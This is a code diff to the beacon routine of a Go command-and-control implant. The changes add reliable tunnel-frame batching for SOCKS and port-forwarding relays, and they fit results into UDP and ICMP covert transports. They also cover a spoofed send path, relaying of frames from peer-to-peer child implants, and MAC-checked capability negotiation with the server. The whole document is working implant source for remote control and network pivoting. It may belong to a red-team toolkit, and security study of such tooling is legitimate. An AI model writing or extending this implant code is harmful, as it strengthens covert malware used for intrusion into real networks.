@@ -69,25 +69,23 @@ func doBeacon() {
 
 	info := getSystemInfo()
 
-	// Collect pending SOCKS relay data
-	socksData := socksCollectOutbound()
+	// Collect one stable tunnel batch. Failed negotiated beacons restore these
+	// exact frames (including their IDs); accepted beacons reap drained legs.
+	batch := collectTunnelOutboundBatch()
+	socksData := make([]socksFrame, 0, len(batch.socks)+len(batch.rportfwd)+len(batch.lportfwd))
+	socksData = append(socksData, batch.socks...)
+	socksData = append(socksData, batch.rportfwd...)
+	socksData = append(socksData, batch.lportfwd...)
 	if len(socksData) > 0 {
 		inFastMode.Store(true) // fast poll while SOCKS is active
 	}
-
-	// Collect rportfwd data alongside SOCKS frames
-	rpfData := rportfwdCollectOutbound()
-	if len(rpfData) > 0 {
-		socksData = append(socksData, rpfData...)
-		inFastMode.Store(true)
-	}
-
-	// Collect lportfwd tunneled data (local listener -> C2 -> target)
-	lpfData := lportfwdCollectOutbound()
-	if len(lpfData) > 0 {
-		socksData = append(socksData, lpfData...)
-		inFastMode.Store(true)
-	}
+	beaconAccepted := false
+	defer func() {
+		if !beaconAccepted {
+			restoreInflightTunnelAcks()
+			retryTunnelOutboundBatch(batch)
+		}
+	}()
 
 	// Collect P2P child results to relay
 	p2pRelayMu.Lock()
@@ -137,6 +135,14 @@ func doBeacon() {
 	pendingMu.Unlock()
 
 	taskCapacity := availableTaskCapacity()
+	relayedFrames := p2pDrainChildFrames()
+	var withheldRelayedFrames []protocol.RelayedFrame
+	defer func() {
+		if !beaconAccepted {
+			p2pRequeueChildFrames(relayedFrames)
+		}
+		p2pRequeueChildFrames(withheldRelayedFrames)
+	}()
 	req := BeaconRequest{
 		UUID:            agentUUID,
 		ProtocolVersion: CurrentProtocolVersion,
@@ -144,17 +150,66 @@ func doBeacon() {
 		Info:            info,
 		// Advertise that this implant can inflate gzip plaintexts. The peer
 		// only compresses after seeing this, so old servers keep sending plain.
-		Compression:    "gzip",
-		Results:        resultsCopy,
-		AckTaskIDs:     acksCopy,
-		TaskCapacity:   &taskCapacity,
-		SocksData:      socksData,
-		Relayed:        relayedResults,
-		RelayedFrames:  p2pDrainChildFrames(),
-		DroppedResults: int(takeDroppedResultsCount()),
+		Compression:   "gzip",
+		Results:       resultsCopy,
+		AckTaskIDs:    acksCopy,
+		TaskCapacity:  &taskCapacity,
+		SocksData:     socksData,
+		Relayed:       relayedResults,
+		RelayedFrames: relayedFrames,
+	}
+	req.TunnelReliability = protocol.TunnelReliabilityFrameIDV1
+	attachPendingTunnelAcks(&req)
+
+	transport := effectiveTransport()
+	if transport == "udp" || transport == "icmp" {
+		kept, withheld, err := fitDatagramResults(req, resultsCopy)
+		if err != nil {
+			requeuePendingBeacon(resultsCopy, acksCopy)
+			noteTransportError(err.Error())
+			beaconConsecutiveFailures++
+			return
+		}
+		if len(withheld) > 0 {
+			resultsCopy = kept
+			req.Results = kept
+			pendingMu.Lock()
+			inflightResults = kept
+			pendingResults = append(withheld, pendingResults...)
+			pendingMu.Unlock()
+			markPendingResultsDirty()
+		}
+		remainder, err := fitDatagramTunnelFrames(&req)
+		if err != nil {
+			requeuePendingBeacon(resultsCopy, acksCopy)
+			noteTransportError(err.Error())
+			beaconConsecutiveFailures++
+			return
+		}
+		for i := range remainder.droppedSocks {
+			releaseTunnelBytes(tunnelFrameBytes(remainder.droppedSocks[i]))
+			recordTunnelDrop(remainder.droppedSocks[i])
+		}
+		// Restore only the withheld suffix now, preserving each relay's
+		// ownership. The included prefixes are retried by the batch defer on
+		// failure and acknowledged on success, so closed connections with a
+		// withheld tail cannot be reaped prematurely.
+		withheldSocks, withheldRportfwd, withheldLportfwd := splitTunnelOutboundFrames(remainder.socks)
+		tunnelOutboundBatch{socks: withheldSocks, rportfwd: withheldRportfwd, lportfwd: withheldLportfwd}.requeue()
+		batch.socks, batch.rportfwd, batch.lportfwd = splitTunnelOutboundFrames(req.SocksData)
+		batch.retainedBytes = retainedTunnelFramesBytes(batch.socks) + retainedTunnelFramesBytes(batch.rportfwd) + retainedTunnelFramesBytes(batch.lportfwd)
+		relayedFrames = req.RelayedFrames
+		withheldRelayedFrames = remainder.relayed
+	}
+	req.DroppedResults = int(takeDroppedResultsCount())
+
+	body, marshalErr := json.Marshal(req)
+	if marshalErr != nil {
+		requeuePendingBeacon(resultsCopy, acksCopy)
+		noteTransportError("marshal beacon request: " + marshalErr.Error())
+		return
 	}
 
-	body, _ := json.Marshal(req)
 	// Once the server has advertised that it can inflate, compress the
 	// plaintext BEFORE AEAD (ciphertext itself is incompressible). The gzip
 	// prefix lives inside the authenticated ciphertext, so it cannot be forged.
@@ -194,6 +249,7 @@ func doBeacon() {
 	var respBody []byte
 	sendStarted := time.Now()
 	runBeaconSendSpoofed(func() {
+		batch.markTransportDispatch(frameKind)
 		curProto, curBT := getProtocol(), getBeaconTransport()
 		switch {
 		case P2PParent != "":
@@ -286,7 +342,11 @@ func doBeacon() {
 		seqMu.Unlock()
 		beaconConsecutiveFailures++
 		if Debug {
-			fmt.Printf("[!] Beacon returned nil, consecutive failures: %d\n", beaconConsecutiveFailures)
+			if reason := transportErrorSnapshot(); reason != "" {
+				fmt.Printf("[!] Beacon returned nil (%s), consecutive failures: %d\n", reason, beaconConsecutiveFailures)
+			} else {
+				fmt.Printf("[!] Beacon returned nil, consecutive failures: %d\n", beaconConsecutiveFailures)
+			}
 		}
 		return
 	}
@@ -297,13 +357,15 @@ func doBeacon() {
 	switch frameKind {
 	case agentFrameRegister, agentFrameHandshake:
 		var authResp struct {
-			Seq           uint64 `json:"seq"`
-			RegOK         bool   `json:"reg_ok"`
-			ECDHPub       string `json:"ecdh_pub"`
-			Mac           string `json:"mac"`
-			Reregister    bool   `json:"reregister"`
-			NetworkConfig string `json:"network_config"`
-			SessionCipher string `json:"sc"`
+			Seq                  uint64 `json:"seq"`
+			RegOK                bool   `json:"reg_ok"`
+			ECDHPub              string `json:"ecdh_pub"`
+			Mac                  string `json:"mac"`
+			Reregister           bool   `json:"reregister"`
+			NetworkConfig        string `json:"network_config"`
+			SessionCipher        string `json:"sc"`
+			TunnelReliability    string `json:"tunnel_reliability"`
+			TunnelReliabilityMAC string `json:"tunnel_reliability_mac"`
 		}
 		if err := json.Unmarshal(respBody, &authResp); err != nil {
 			if Debug {
@@ -325,6 +387,7 @@ func doBeacon() {
 			noteBeaconFailure(resultsInFrame, resultsCopy, acksCopy)
 			return
 		}
+		applyAuthTunnelReliability(authResp.TunnelReliability, authResp.TunnelReliabilityMAC)
 		if authResp.Reregister {
 			// The server lost our registration (e.g. the implant row was deleted
 			// server-side). Re-enroll with a fresh registration frame on the next
@@ -424,6 +487,7 @@ func doBeacon() {
 			inFastMode.Store(true)
 			return
 		}
+		tunnelReliability.Store(resp.TunnelReliability == protocol.TunnelReliabilityFrameIDV1)
 		// Learn whether the server can inflate our compressed plaintexts. It
 		// advertises this inside the AEAD-authenticated response, so a MITM
 		// cannot turn compression on by rewriting a cleartext field.
@@ -446,9 +510,13 @@ func doBeacon() {
 		// speaks. A deprecated version still works, but the implant has to be
 		// rebuilt before the compatibility window closes for it.
 		noteServerProtocolVersion(resp.ProtocolVersion, resp.ProtocolDeprecated)
+		beaconAccepted = true
 		// The reply decrypted, so the server processed this frame: the results
 		// carried by it no longer need to stay in the crash-recovery spool.
 		clearInflightResults()
+		clearInflightTunnelAcks()
+		batch.acknowledge()
+		noteTransportError("")
 		beaconConsecutiveFailures = 0
 		// Fast-forward if the server is ahead of us (guards against a desync
 		// where our persisted sequence drifted behind the server's last_seq).
@@ -480,9 +548,13 @@ func doBeacon() {
 		}
 	}
 
-	// Process SOCKS relay frames from server (before tasks, so connect arrives first)
 	if len(resp.SocksFrames) > 0 {
-		socksProcessFrames(resp.SocksFrames)
+		consumed := socksProcessFrames(resp.SocksFrames)
+		if tunnelReliability.Load() {
+			for _, id := range consumed {
+				queueTunnelAck(id)
+			}
+		}
 	}
 
 	// Distribute relayed tasks to P2P children
@@ -513,6 +585,14 @@ func doBeacon() {
 	for _, task := range resp.Tasks {
 		enqueueTask(task)
 	}
+}
+
+// applyAuthTunnelReliability enables frame IDs only after the capability is
+// authenticated with the registration key. The enclosing auth-response MAC
+// does not cover this optional field, so capability equality alone is unsafe.
+func applyAuthTunnelReliability(capability, mac string) {
+	tunnelReliability.Store(capability == protocol.TunnelReliabilityFrameIDV1 &&
+		protocol.VerifyTunnelReliabilityMAC(agentRegKey, agentUUID, capability, mac))
 }
 
 // protocolVersionNoticeShown keeps the protocol notice to one line per
